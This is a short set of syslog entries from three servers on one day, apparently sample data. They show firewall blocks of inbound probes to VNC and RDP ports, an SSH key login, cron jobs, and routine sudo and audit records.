+<4>1 2026-08-03T13:18:52.508Z web-srv-01 kernel 0 ID47 - [UFW BLOCK] IN=eth0 OUT= SRC=203.0.113.168 DST=10.10.5.10 LEN=60 PROTO=TCP SPT=36484 DPT=5900
+<38>1 2026-08-03T13:20:55.530Z app-srv-01 sshd 19044 AUTHOK [auth@32473 user="deploy" src="10.10.4.31"] Accepted publickey for deploy from 10.10.4.31 port 38819 ssh2
+<78>1 2026-08-03T13:29:43.466Z db-srv-01 CRON 16214 ID47 - (root) CMD (run-parts /etc/cron.hourly)
+<85>1 2026-08-03T13:33:01.167Z web-srv-01 sudo 7951 ID47 - deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/apt update
+<86>1 2026-08-03T13:35:41.645Z db-srv-01 audit 7848 ID47 - EXECVE user=deploy cmd=df -h
+<30>1 2026-08-03T13:45:32.423Z web-srv-01 systemd 1 ID47 - Started Daily apt download activities.
+<4>1 2026-08-03T13:46:09.952Z app-srv-01 kernel 0 ID47 - [UFW BLOCK] IN=eth0 OUT= SRC=203.0.113.119 DST=10.10.5.10 LEN=60 PROTO=TCP SPT=44296 DPT=5900
+<4>1 2026-08-03T13:51:52.615Z app-srv-01 kernel 0 ID47 - [UFW BLOCK] IN=eth0 OUT= SRC=203.0.113.143 DST=10.10.5.10 LEN=60 PROTO=TCP SPT=49775 DPT=3389
+<78>1 2026-08-03T13:55:16.257Z app-srv-01 CRON 15888 ID47 - (root) CMD (/usr/local/bin/backup.sh)
